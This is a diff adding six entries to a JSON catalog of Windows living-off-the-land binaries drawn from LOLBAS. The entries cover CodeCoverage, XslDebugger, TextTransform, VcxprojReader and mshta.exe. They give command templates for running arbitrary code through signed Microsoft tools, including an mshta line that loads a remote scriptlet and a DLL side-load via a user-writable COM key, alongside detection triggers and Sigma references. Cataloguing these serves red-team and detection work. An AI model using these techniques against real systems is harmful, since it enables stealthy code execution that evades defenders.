@@ -1,5 +1,5 @@
 {
-"count": 3341,
+"count": 3347,
 "entries": [
 {
 "id": "wadcoms/ADCSEnumaration",
@@ -72849,6 +72849,42 @@
 ]
 },
 {
+"id": "lolbas/T3RoZXJNU0JpbmFyaWVzL01pY3Jvc29mdC5Db2RlQ292ZXJhZ2UuQ29uc29sZS55bWw/RXhlY3V0ZQ/0",
+"type": "binary",
+"platform": "windows",
+"name": "Microsoft.CodeCoverage.Console.exe",
+"aliases": [
+"microsoft.codecoverage.console"
+],
+"phases": [
+"execution"
+],
+"capabilities": [
+"command-execution"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1127"
+],
+"commands": [
+{
+"template": "Microsoft.CodeCoverage.Console.exe collect {CMD}",
+"comment": "Executes an arbitrary command as a child of the signed code-coverage host via `CodeCoverage.exe`, breaking the parent-process lineage that would normally point at the real launcher."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "Microsoft.CodeCoverage.Console.exe or CodeCoverage.exe as the parent of a shell or script interpreter such as powershell.exe or cmd.exe"
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/OtherMSBinaries/Microsoft.CodeCoverage.Console/"
+],
+"tags": [
+"windows",
+"lolbas"
+]
+},
+{
 "id": "lolbas/T3RoZXJNU0JpbmFyaWVzL01pY3Jvc29mdC5Ob2RlanNUb29scy5QcmVzc0FueUtleS55bWw/RXhlY3V0ZQ/0",
 "type": "binary",
 "platform": "windows",
@@ -73011,6 +73047,42 @@
 },
 "references": [
 "https://lolbas-project.github.io/lolbas/Binaries/Microsoft.Workflow.Compiler/"
+],
+"tags": [
+"windows",
+"lolbas"
+]
+},
+{
+"id": "lolbas/T3RoZXJNU0JpbmFyaWVzL01pY3Jvc29mdC5Yc2xEZWJ1Z2dlci5Ib3N0LnltbA/RXhlY3V0ZQ/0",
+"type": "binary",
+"platform": "windows",
+"name": "Microsoft.XslDebugger.Host.exe",
+"aliases": [
+"microsoft.xsldebugger.host"
+],
+"phases": [
+"execution"
+],
+"capabilities": [
+"command-execution"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1220"
+],
+"commands": [
+{
+"template": "Microsoft.XslDebugger.Host.exe {PATH_ABSOLUTE:.xml} {PATH_ABSOLUTE:.xsl} /enable:all",
+"comment": "Execute C#/JScript/VBScript code through XML/XSL Transformation."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "Microsoft.XslDebugger.Host.exe execution outside of devenv.exe parent process"
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/OtherMSBinaries/Microsoft.XslDebugger.Host/"
 ],
 "tags": [
 "windows",
@@ -74378,6 +74450,47 @@
 {
 "template": "mshta.exe javascript:a=GetObject(\"script:{REMOTEURL:.sct}\").Exec();close();",
 "comment": "Executes JavaScript supplied as a command line argument."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "mshta.exe executing raw or obfuscated script within the command-line",
+"detection_refs": [
+"https://github.com/SigmaHQ/sigma/blob/c04bef2fbbe8beff6c7620d5d7ea6872dbe7acba/rules/windows/process_creation/proc_creation_win_mshta_susp_pattern.yml",
+"https://github.com/SigmaHQ/sigma/blob/c04bef2fbbe8beff6c7620d5d7ea6872dbe7acba/rules/windows/process_creation/proc_creation_win_hktl_invoke_obfuscation_via_use_mhsta.yml",
+"https://github.com/SigmaHQ/sigma/blob/c04bef2fbbe8beff6c7620d5d7ea6872dbe7acba/rules/windows/process_creation/proc_creation_win_mshta_lethalhta_technique.yml",
+"https://github.com/SigmaHQ/sigma/blob/c04bef2fbbe8beff6c7620d5d7ea6872dbe7acba/rules/windows/process_creation/proc_creation_win_mshta_javascript.yml",
+"https://github.com/SigmaHQ/sigma/blob/6312dd1d44d309608552105c334948f793e89f48/rules/windows/file/file_event/file_event_win_net_cli_artefact.yml",
+"https://github.com/SigmaHQ/sigma/blob/62d4fd26b05f4d81973e7c8e80d7c1a0c6a29d0e/rules/windows/image_load/image_load_susp_script_dotnet_clr_dll_load.yml"
+]
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/Binaries/Mshta/"
+],
+"tags": [
+"windows",
+"lolbas"
+]
+},
+{
+"id": "lolbas/T1NCaW5hcmllcy9Nc2h0YS55bWw/RXhlY3V0ZQ/5",
+"type": "binary",
+"platform": "windows",
+"name": "Mshta.exe",
+"phases": [
+"execution"
+],
+"capabilities": [
+"command-execution"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1218.005"
+],
+"commands": [
+{
+"template": "mshta.exe",
+"comment": "Reads the default value of `HKCU\\Software\\Classes\\CLSID\\{25336920-03F9-11CF-8FD0-00AA00686F13}\\InProcServer32` and passes it to LoadLibrary, loading that DLL in-process. Pointing this user-writable value at an attacker DLL side-loads it through the signed mshta.exe with an empty command line."
 }
 ],
 "opsec": {
@@ -82088,6 +82201,72 @@
 ]
 },
 {
+"id": "lolbas/T3RoZXJNU0JpbmFyaWVzL1RleHRUcmFuc2Zvcm0ueW1s/RXhlY3V0ZQ/0",
+"type": "binary",
+"platform": "windows",
+"name": "TextTransform.exe",
+"phases": [
+"execution"
+],
+"capabilities": [
+"command-execution"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1127"
+],
+"commands": [
+{
+"template": "TextTransform.exe {PATH:.tt}",
+"comment": "Executes code contained in a T4 template file (.tt) as VB.net or C# (with full .NET Framework access)."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "TextTransform.exe process execution outside of a typical Visual Studio development context."
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/OtherMSBinaries/TextTransform/"
+],
+"tags": [
+"windows",
+"lolbas"
+]
+},
+{
+"id": "lolbas/T3RoZXJNU0JpbmFyaWVzL1RleHRUcmFuc2Zvcm1Db3JlLnltbA/RXhlY3V0ZQ/0",
+"type": "binary",
+"platform": "windows",
+"name": "TextTransformCore.exe",
+"phases": [
+"execution"
+],
+"capabilities": [
+"command-execution"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1127"
+],
+"commands": [
+{
+"template": "TextTransformCore.exe {PATH:.tt}",
+"comment": "Executes code contained in a T4 template file (.tt) as VB.net or C# (with full .NET Framework access)."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "TextTransformCore.exe process execution outside of a typical Visual Studio development context."
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/OtherMSBinaries/TextTransformCore/"
+],
+"tags": [
+"windows",
+"lolbas"
+]
+},
+{
 "id": "loldrivers/bd9f084e-b235-4978-bf2a-5f1dc02937df",
 "type": "driver",
 "platform": "windows",
@@ -83667,6 +83846,39 @@
 },
 "references": [
 "https://lolbas-project.github.io/lolbas/OtherMSBinaries/VsLaunchBrowser/"
+],
+"tags": [
+"windows",
+"lolbas"
+]
+},
+{
+"id": "lolbas/T3RoZXJNU0JpbmFyaWVzL1ZjeHByb2pSZWFkZXIueW1s/RXhlY3V0ZQ/0",
+"type": "binary",
+"platform": "windows",
+"name": "VcxprojReader.exe",
+"phases": [
+"execution"
+],
+"capabilities": [
+"command-execution"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1127"
+],
+"commands": [
+{
+"template": "VcxprojReader.exe /DataBase:x /WriteProjectData /WriteDynamicConfigData \"/p:Configuration=Debug;Platform=x64\" \"{PATH_ABSOLUTE:.csproj}\"",
+"comment": "Loads caller-controlled MSBuild XML and executes a redefined design-time target, such as GetProjectDirectories. CodeTaskFactory can compile and execute inline C# inside VcxprojReader.exe, while an Exec task can launch a child process. No payload DLL, signing, or host relocation is required; the input extension is not enforced and MOTW on the tested XML was ignored on this CLI path."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "VcxprojReader.exe with an interactive or non-Visual-Studio parent."
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/OtherMSBinaries/VcxprojReader/"
 ],
 "tags": [
 "windows",
